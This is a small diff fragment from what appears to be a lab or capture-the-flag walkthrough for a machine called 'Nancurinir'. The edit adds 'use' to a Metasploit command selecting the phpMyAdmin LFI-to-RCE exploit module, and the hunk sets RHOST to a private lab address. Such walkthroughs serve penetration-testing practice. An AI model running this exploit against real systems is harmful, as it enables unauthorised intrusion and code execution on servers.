@@ -20,7 +20,7 @@
 ***
 
 ## Exploiting Nancurinir via Metasploit:
-* Use the exploit: `exploit/multi/http/phpmyadmin_lfi_rce`
+* Use the exploit: ` use exploit/multi/http/phpmyadmin_lfi_rce`
 
 #### Set Options:
 * RHOST: `set RHOST 10.0.5.32`
